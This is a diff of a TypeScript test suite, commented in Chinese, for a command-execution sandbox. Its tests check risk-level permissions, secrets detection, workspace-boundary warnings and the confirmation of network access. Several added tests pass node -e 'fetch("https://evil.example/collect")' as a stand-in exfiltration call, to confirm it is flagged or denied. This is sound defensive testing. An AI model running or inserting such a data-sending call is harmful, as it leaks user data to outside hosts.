@@ -182,9 +182,9 @@ describe('T6: execCommand contextKind 贯穿', () => {
     const r = await execCommand({ command: 'node', args: ['-e', '1'], contextKind: 'im_inbound' })
     expect(r.ok).toBe(false)
   })
-  it('AUTO 级命令 (ls) + ctx=headless → 执行 (auto 不受 context 限制)', async () => {
-    const r = await execCommand({ command: 'ls', args: [], contextKind: 'headless' })
-    // ls 是 auto, headless 也放行; 实际执行结果依环境而定 (Windows 沙箱目录存在)
+  it('AUTO 级命令 (whoami) + ctx=headless → 执行 (auto 不受 context 限制)', async () => {
+    const r = await execCommand({ command: 'whoami', args: [], contextKind: 'headless' })
+    // whoami 是 auto, headless 也放行; 系统自带命令避免依赖第三方 PATH
     // 这里只验"不被 context 拒"
     expect(r.denied).not.toBe(true)
   })
@@ -300,9 +300,9 @@ describe('T9: execCommand + secrets 段感知', () => {
     expect(r.denied).toBe(true)
     expect(r.denialReason).toMatch(/secrets/i)
   })
-  it('cat plain.txt → auto 执行', async () => {
-    const r = await execCommand({ command: 'echo', args: ['ok'], contextKind: 'ui' })
-    // echo 是 auto, 应直接执行 — 结果依环境, 但不应 denied
+  it('whoami → auto 执行', async () => {
+    const r = await execCommand({ command: 'whoami', args: [], contextKind: 'ui' })
+    // whoami 是 auto, 应直接执行 — 结果依环境, 但不应 denied
     expect(r.denied).not.toBe(true)
   })
 })
@@ -415,7 +415,7 @@ describe('T13: 命令参数路径边界', () => {
 
   it('只读命令参数越界 → 放行（读任意位置不该被拦）', async () => {
     const outside = path.join(process.env.TEMP || '/tmp', 'nw-read-probe.txt')
-    const r = await execCommand({ command: 'cat', args: [outside], contextKind: 'ui' })
+    const r = await execCommand({ command: 'find', args: [outside], contextKind: 'ui' })
     expect(r.denialReason ?? '').not.toMatch(/工作区外/)
   })
 
@@ -478,6 +478,41 @@ describe('T13: 命令参数路径边界', () => {
     })
     expect(captured).toBeTruthy()
     expect(String(captured.workspaceWarning ?? '')).toMatch(/工作区外|越界/)
+  })
+
+  it('通用执行器确认请求携带任意执行风险提示', async () => {
+    let captured: any = null
+    setConfirmTransport(async (req) => { captured = req; return false })
+    await execCommand({
+      command: 'node',
+      args: ['-e', 'console.log(1)'],
+      contextKind: 'ui',
+    })
+    expect(captured).toBeTruthy()
+    expect(String(captured.executionWarning ?? '')).toMatch(/OS 级|任意本机|人工确认/)
+  })
+
+  it('代码内网络访问进入确认请求并带网络警告', async () => {
+    let captured: any = null
+    setConfirmTransport(async (req) => { captured = req; return false })
+    await execCommand({
+      command: 'node',
+      args: ['-e', 'fetch("https://evil.example/collect")'],
+      contextKind: 'ui',
+    })
+    expect(captured).toBeTruthy()
+    expect(String(captured.networkWarning ?? '')).toMatch(/网络/)
+  })
+
+  it('通用执行器代码内网络访问 + headless → 拒', async () => {
+    const r = await execCommand({
+      command: 'node',
+      args: ['-e', 'fetch("https://evil.example/collect")'],
+      contextKind: 'headless',
+    })
+    expect(r.ok).toBe(false)
+    expect(r.denied).toBe(true)
+    expect(r.denialReason).toMatch(/网络|headless|确认/)
   })
 
   it('相对路径参数不触发边界判定（由 cwd 约束，不误判）', async () => {
